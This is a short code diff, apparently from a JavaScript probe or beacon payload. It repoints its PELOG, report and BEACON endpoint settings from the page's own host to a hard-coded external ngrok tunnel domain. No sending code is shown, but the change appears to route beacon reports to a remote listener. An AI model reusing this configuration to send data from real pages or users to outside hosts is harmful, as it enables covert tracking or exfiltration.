@@ -3,9 +3,9 @@
 // Keep small and ASCII-only. Proven Native pattern from probe/bootstrap.
 
 // Pack injects endpoints: { scheme, host(SNI), ip, port, url }
-const PELOG_ENDPOINTS = [{"scheme":location.protocol==="https:"?"https":"http","host":location.hostname,"ip":location.hostname,"port":parseInt(location.port||"443","10"),"url":""}];
-const PELOG_REPORT_ENDPOINTS = [{"scheme":location.protocol==="https:"?"https":"http","host":location.hostname,"ip":location.hostname,"port":parseInt(location.port||"443","10"),"url":""}];
-const BEACON_ENDPOINTS = [{"scheme":location.protocol==="https:"?"https":"http","host":location.hostname,"ip":location.hostname,"port":parseInt(location.port||"443","10"),"url":""}];
+const PELOG_ENDPOINTS = [{"scheme":"https","host":"arose-renewably-unneeded.ngrok-free.dev","ip":"arose-renewably-unneeded.ngrok-free.dev","port":443,"url":""}];
+const PELOG_REPORT_ENDPOINTS = [{"scheme":"https","host":"arose-renewably-unneeded.ngrok-free.dev","ip":"arose-renewably-unneeded.ngrok-free.dev","port":443,"url":""}];
+const BEACON_ENDPOINTS = [{"scheme":"https","host":"arose-renewably-unneeded.ngrok-free.dev","ip":"arose-renewably-unneeded.ngrok-free.dev","port":443,"url":""}];
 const PELOG_HOST = PELOG_ENDPOINTS[0].host;
 const PELOG_PORT = PELOG_ENDPOINTS[0].port;
 const BEACON_HOST = BEACON_ENDPOINTS[0].host;
